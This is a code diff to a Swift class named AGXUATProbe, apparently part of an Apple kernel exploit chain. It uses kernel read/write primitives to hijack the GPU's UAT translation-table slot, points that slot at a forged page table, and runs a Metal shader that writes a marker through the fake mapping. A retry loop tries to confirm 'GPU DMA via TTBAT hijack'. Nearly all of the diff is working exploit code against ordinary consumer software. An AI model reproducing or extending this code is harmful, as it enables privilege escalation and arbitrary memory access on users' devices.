@@ -710,6 +710,19 @@ final class AGXUATProbe {
         let tb = kread64(K.uatRegionGlobals &+ slide &+ 0x10)
         guard isKernelPtr(tb) else { emit("TTB: no TTBAT"); return }
 
+        // Writability check on an unused context slot (63). The active slot is
+        // refreshed by the firmware on context switches, so a spare slot tells
+        // us whether the mapping itself accepts writes.
+        let spare = tb &+ UInt64(63 * 16)
+        let spareOrig = kread64(spare)
+        let spareMagic: UInt64 = (0x3f << 48) | 0x1000_0000 | 1
+        ds_kwrite64(spare, spareMagic)
+        let spareRead = kread64(spare)
+        emit(String(format: "TTB: spare63 orig=0x%llx wrote=0x%llx read=0x%llx %@",
+                    spareOrig, spareMagic, spareRead,
+                    spareRead == spareMagic ? "STUCK" : "REVERTED"))
+        ds_kwrite64(spare, spareOrig)
+
         let want = (UInt64(mA) << 32) | UInt64(mA)
         let pcA = (vaA >> 36) & 7
         let pdA = (vaA >> 25) & 0x7ff
@@ -773,41 +786,46 @@ final class AGXUATProbe {
             let asid = (orig >> 48) & 0xffff
             let newTTBR = (asid << 48) | (paA & 0x0000_ffff_ffff_ffff) | 1
             emit(String(format: "TTB: TTBAT slot=0x%llx orig=0x%llx new=0x%llx", slot, orig, newTTBR))
-            ds_kwrite64(slot, newTTBR)
-            let rb = kread64(slot)
-            emit(String(format: "TTB: readback=0x%llx", rb))
-            guard rb == newTTBR else {
-                emit("TTB: TTBAT write did not stick")
-                ds_kwrite64(slot, orig)
-                return
+
+            func wrFake() -> UInt32 {
+                if let cb = queue.makeCommandBuffer(), let enc = cb.makeComputeCommandEncoder() {
+                    enc.setComputePipelineState(wrPSO)
+                    enc.setBuffer(a, offset: 0, index: 0)
+                    var delta = Int64(bitPattern: fakeVA &- vaA)
+                    var val: UInt64 = 0xDEAD_BEEF_CAFE_BABE
+                    withUnsafeBytes(of: &delta) { raw in
+                        enc.setBytes(raw.baseAddress!, length: 8, index: 1)
+                    }
+                    withUnsafeBytes(of: &val) { raw in
+                        enc.setBytes(raw.baseAddress!, length: 8, index: 2)
+                    }
+                    enc.dispatchThreadgroups(MTLSize(width: 1, height: 1, depth: 1),
+                                             threadsPerThreadgroup: MTLSize(width: 1, height: 1, depth: 1))
+                    enc.endEncoding()
+                    cb.commit()
+                    cb.waitUntilCompleted()
+                    return cb.status.rawValue
+                }
+                return 0xffff_ffff
             }
 
-            _ = touch(a, value: 0x11111111, queue: queue, pso: pso)
-            if let cb = queue.makeCommandBuffer(), let enc = cb.makeComputeCommandEncoder() {
-                enc.setComputePipelineState(wrPSO)
-                enc.setBuffer(a, offset: 0, index: 0)
-                var delta = Int64(bitPattern: fakeVA &- vaA)
-                var val: UInt64 = 0xDEAD_BEEF_CAFE_BABE
-                withUnsafeBytes(of: &delta) { raw in
-                    enc.setBytes(raw.baseAddress!, length: 8, index: 1)
+            var proved = false
+            for attempt in 0..<5 {
+                ds_kwrite64(slot, newTTBR)
+                let rb = kread64(slot)
+                let st = wrFake()
+                let h = a.contents().load(fromByteOffset: 0x2000, as: UInt64.self)
+                emit(String(format: "TTB: attempt %d readback=0x%llx status=%u A[0x2000]=0x%llx",
+                            attempt, rb, st, h))
+                if h == 0xDEAD_BEEF_CAFE_BABE {
+                    proved = true
+                    break
                 }
-                withUnsafeBytes(of: &val) { raw in
-                    enc.setBytes(raw.baseAddress!, length: 8, index: 2)
-                }
-                enc.dispatchThreadgroups(MTLSize(width: 1, height: 1, depth: 1),
-                                         threadsPerThreadgroup: MTLSize(width: 1, height: 1, depth: 1))
-                enc.endEncoding()
-                cb.commit()
-                cb.waitUntilCompleted()
-                emit("TTB: wr64 status=\(cb.status.rawValue) err=\(cb.error?.localizedDescription ?? "none")")
             }
-
-            let hit = a.contents().load(fromByteOffset: 0x2000, as: UInt64.self)
-            emit(String(format: "TTB: A[0x2000]=0x%llx", hit))
-            if hit == 0xDEAD_BEEF_CAFE_BABE {
+            if proved {
                 emit("TTB: *** GPU DMA PROOF via TTBAT hijack ***")
             } else {
-                emit("TTB: no DMA marker (TTBR not reloaded or fake table rejected)")
+                emit("TTB: no DMA marker (TTBAT reverted or TTBR not reloaded)")
             }
 
             ds_kwrite64(slot, orig)
